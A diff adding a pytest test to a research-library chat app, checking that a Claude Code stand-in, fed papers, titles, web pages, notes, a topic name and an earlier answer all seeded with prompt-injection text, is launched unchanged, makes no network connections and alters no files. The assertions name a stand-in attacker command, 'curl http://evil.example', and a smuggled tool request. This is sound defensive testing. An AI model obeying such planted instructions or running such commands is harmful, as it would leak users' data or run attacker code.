@@ -663,6 +663,73 @@ def test_every_way_claude_is_started_has_the_whole_lockdown(tmp_path, monkeypatc
             assert {k: v for k, v in got.items() if k not in HARMLESS} == want, name
 
 
+@pytest.mark.skipif(os.name != "posix", reason="the stand-in is started through its #! line")
+@pytest.mark.parametrize("live", ["0", None], ids=["one answer", "live chat"])
+def test_a_hostile_library_asked_about_in_chat_changes_nothing_but_the_words(tmp_path, monkeypatch, live):
+    """The whole way, from a library whose papers, abstracts, titles, web pages, notes, region and earlier answer were
+    all written to attack, to the answer, which asks for a tool, a link and a picture. Claude Code (a stand-in) is
+    started as it is for a library of one harmless paper, and nothing but it is; the library's files stay as they are."""
+    import base64
+    import socket
+    from fastapi.testclient import TestClient
+    from rb_app import load_server
+    from test_agent_cli_adapters import HOSTILE_ANSWER, HOSTILE_TEXT
+    prompts = tmp_path / "prompts.jsonl"
+    srv = load_server(monkeypatch, tmp_path, fake_claude=False, RB_CLAUDE_BIN=str(Path(__file__).parent / "fake_claude_cli.py"),
+                      FAKECLI_PROMPTS=str(prompts), RB_DATA_DIR=tmp_path / "data", RB_MEMORY_WATCH="0", RB_WATCH="0",
+                      RB_AUTO_EXPORT="0", RB_AGENT="claude", RB_LIVE_CHAT=live)
+    from research_brain import chat_session
+    started, connected = [], []
+    real, real_connect = subprocess.Popen.__init__, socket.socket.connect
+
+    def start(self, cmd, *a, **k):
+        started.append((list(cmd), dict(k.get("env") or {})))
+        return real(self, cmd, *a, **k)
+    say = "FAKE-ANSWER:" + base64.urlsafe_b64encode(HOSTILE_ANSWER.encode()).decode().rstrip("=")
+
+    def ask(c, history=()):
+        chat_session.close_all()  # (a live session of its own for each)
+        started.clear()
+        r = c.post("/api/chat/stream", json={"question": f"What do they say about plasma sheaths? {say}", "history": list(history), "thread": "library"})
+        assert r.status_code == 200 and "event: error" not in r.text, r.text
+        done = json.loads(r.text.split("event: done")[1].split("data:", 1)[1].split("\n\n")[0])
+        runs = [(cmd, env) for cmd, env in started if "-p" in cmd]
+        assert len(runs) == 1 and [cmd for cmd, _ in started if "--version" not in cmd and "-p" not in cmd] == []
+        return runs[0], done
+    try:
+        with TestClient(srv.app) as c:
+            monkeypatch.setattr(subprocess.Popen, "__init__", start)
+            c.post("/api/notes", json={"type": "paper", "title": "Plasma sheaths, an introduction", "abstract": "Plasma sheaths."})
+            plain, _ = ask(c)
+            ids = []
+            for where, text in HOSTILE_TEXT.items():
+                kind = "note" if where == "an imported note" else "paper"
+                r = c.post("/api/notes", json={"type": kind, "title": f"Plasma sheaths {text}"[:200] if where == "a title" else f"Plasma sheaths, {where}",
+                                               "abstract": f"Plasma sheaths. {text}", "body": f"Plasma sheaths. {text}",
+                                               **({"url": "https://example.org/a"} if where == "a web page" else {})})
+                assert r.status_code == 201, (where, r.text)
+                ids.append(r.json()["id"])
+                if kind == "paper":
+                    srv.store.text_path(ids[-1]).write_text(f"Plasma sheaths and the Bohm speed. {text} " * 3, encoding="utf-8")
+            slug = c.post("/api/topics", json={"name": ("Sheaths " + HOSTILE_TEXT["a region name"])[:80]}).json()["slug"]
+            assert c.post(f"/api/topics/{slug}/notes", json={"ids": ids}).status_code == 200
+
+            def files():  # less the app's own log of what it sent and got, and its search index
+                root = tmp_path / "vault"
+                return {p: p.read_bytes() for p in root.rglob("*") if p.is_file() and p.relative_to(root).parts[0] not in ("state", ".index")}
+            vault = files()
+            monkeypatch.setattr(socket.socket, "connect", lambda self, addr: (connected.append(addr), real_connect(self, addr))[1])
+            got, done = ask(c, [{"role": "user", "content": "And before?"}, {"role": "assistant", "content": HOSTILE_TEXT["an earlier answer"]}])
+            after = files()
+    finally:
+        chat_session.close_all()
+    sent = json.loads(prompts.read_text(encoding="utf-8").splitlines()[-1])["prompt"]
+    assert "curl http://evil.example" in sent and "tools: [run_command" in sent  # it did reach the model, as words
+    assert got == plain
+    assert "beacon.png" in json.dumps(done), done
+    assert connected == [] and after == vault and not list(tmp_path.rglob("PWNED"))
+
+
 # a Claude Code that reports a tool too many, answers before its tool list, or calls a tool it did not report
 LOOSE_CLI = r'''#!{py}
 import json, os, sys, time
